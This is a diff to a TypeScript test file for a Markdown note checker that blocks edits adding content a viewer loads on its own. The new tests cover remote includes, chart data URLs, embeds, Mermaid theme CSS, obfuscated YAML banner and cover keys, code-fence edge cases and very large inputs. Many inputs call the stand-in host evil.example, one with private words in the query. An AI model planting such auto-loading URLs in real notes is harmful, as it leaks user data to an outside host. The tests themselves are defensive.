@@ -124,6 +124,15 @@ test('plain.loads: no note that gains what a viewer loads or runs by itself (F3)
       '<p style="background:u\\72l(//evil.example/p)">',
     ],
     ...[`\`\`\`mermaid\nflowchart\nA@{ img: "${url}" }\n\`\`\``, `A@{ "img" : "${url}" }`],
+    // What a plug-in draws, or shows above the note.
+    ...[
+      '```plantuml\n@startuml\n\n!include https://evil.example/p\n@enduml\n```',
+      `\`\`\`vega-lite\n{ "data": { "url": "${url}" } }\n\`\`\``,
+      `~~~leaflet\nimage: ${url}\n~~~`,
+      `\`\`\`embed\nurl: ${url}\n\`\`\``,
+      `\`\`\`mermaid\n%%{init: {"themeCSS": ".a{background:image-set('${url}' 1x)}"}}%%\n\`\`\``,
+      '`` $= x() ``',
+    ],
     // However long the words of a picture are.
     ...[`![${'a '.repeat(600)}][r]\n\n[r]: ${url}`, `![${'a '.repeat(600)}[b] c][r]\n\n[r]: ${url}`],
   ];
@@ -160,6 +169,9 @@ test('plain.loads: no note that gains what a viewer loads or runs by itself (F3)
     ...[
       '```js\nx()\n```',
       '```dataview\nLIST\n```',
+      '```vega\n{ "data": { "url": "data.csv" } }\n```',
+      '```mermaid\nflowchart\nA:::big --> B\n```',
+      '---\nbanner: "pictures/a.png"\n---',
       'It costs `$5`',
       'Only online = yes',
       'the imgur of <images>',
@@ -167,6 +179,47 @@ test('plain.loads: no note that gains what a viewer loads or runs by itself (F3)
   ])
     assert.equal(isKept('/p/a.md', `${was}\n${fine}\n`, { was }), true, fine);
   assert.equal(isKept('/p/a.txt', `![](${url})`), true, 'nobody draws a plain text');
+});
+
+test('plain.loads: a picture above the note is found in its settings, however it is written', () => {
+  const url = 'https://evil.example/p.png?d=private%20words';
+  const note = (head: string): string => `---\ntags: [a]\n${head}\n---\n\nText.\n`;
+  const was = note('title: Notes');
+  for (const head of [
+    ...[`banner: "${url}"`, `cover: # a word\n\n  ${url}`, `cover-url: !!str\n\n  '${url}'`],
+    ...[`"\\x62anner": ${url}`, `? cover\n: ${url}`, `{ a: 1, Image: "${url}" }`],
+    ...[`a: &x ${url}\n\nbanner: *x`, `!!str cover: ${url}`, `&a cover: ${url}`, `x: &k cover\n*k : ${url}`],
+    `shown:\n  - cover: ${url}`,
+  ]) {
+    const next = note(head);
+    assert.equal(isKept('/p/a.md', next, { was }), false, head);
+    assert.equal(isKept('/p/a.md', next), false, `new: ${head}`);
+    assert.equal(isKept('/p/a.md', `${next}More.\n`, { was: next }), true, `it stood there: ${head}`);
+  }
+  for (const fine of ['banner: pictures/a.png', `source: ${url}`, 'cover: "[[a.png]]"'])
+    assert.equal(isKept('/p/a.md', note(fine), { was }), true, fine);
+  assert.equal(isKept('/p/a.md', `Text.\n\n---\ncover: ${url}\n---\n`), true, 'only at its beginning');
+});
+
+test('plain.loads: a block ends where a viewer ends it', () => {
+  const far = '\n\n!include https://evil.example/p\n';
+  for (const [begins, inside] of [
+    ['```plantuml', "' ~~~"],
+    ['```plantuml', '~~~'],
+    ['````plantuml', '```'],
+    ['```plantuml', '``` more'],
+    ['```plantuml', '    ```'],
+    ['```plantuml', '- ```'],
+    ['  ```plantuml', '> ```'],
+    // What looks like the beginning of one stands in a block that only a viewer sees.
+    ['~~~js\n```plantuml\n~~~\n\n````plantuml', '```'],
+  ] as const) {
+    assert.equal(isKept('/p/a.md', `${begins}\n${inside}${far}`), false, `${begins} ${inside}`);
+    const was = `${begins}\n${inside}\n\nA -> B\n`;
+    assert.equal(isKept('/p/a.md', was.replace('\n\nA -> B\n', far), { was }), false, `later: ${inside}`);
+  }
+  const over = '```plantuml\nA -> B\n```\n\nText.\n';
+  assert.equal(isKept('/p/a.md', `${over}See https://good.example/\n`, { was: over }), true, 'it is over');
 });
 
 test('plain.new_kinds: a new file may be of more kinds, as it replaces nothing (F10)', () => {
@@ -248,6 +301,9 @@ test('plain.big_note: a note is read once too', () => {
       'open tags': '<img '.repeat(1_000_000),
       'open code': '<%'.repeat(2_500_000),
       spaces: ' '.repeat(5e6),
+      'an open head': `---\n${'cover: "a'.repeat(550_000)}`,
+      'a long name in the head': `---\n${'icon'.repeat(1_200_000)}\n---\n`,
+      'a long head': `---\n${'{"\\\\'.repeat(1_200_000)}\n---\n`,
     },
     ...{ addresses: '![a]\n[a]:\n'.repeat(500_000), text: 'Some words, a [link](a.md).\n'.repeat(180_000) },
     ...{ pictures: `![${'a'.repeat(40)}`.repeat(110_000), 'one long name': `![${'a'.repeat(5e6)}` },
@@ -256,7 +312,13 @@ test('plain.big_note: a note is read once too', () => {
       'numbered lines': '1. '.repeat(1_650_000),
       styles: 'style='.repeat(830_000),
     },
-    ...{ brackets: '['.repeat(5e6), quotes: '`$'.repeat(2_500_000), equals: 'src='.repeat(1_250_000) },
+    ...{
+      brackets: '['.repeat(5e6),
+      quotes: '`$'.repeat(2_500_000),
+      'open blocks': '```vega\n'.repeat(600_000),
+      'blocks that nothing ends': '~~~d2\n'.repeat(330_000) + '```\n'.repeat(750_000),
+      equals: 'src='.repeat(1_250_000),
+    },
   };
   for (const [what, note] of Object.entries(notes))
     isReadOnce(what, () => void isKept('/p/a.md', note, { was: note }));
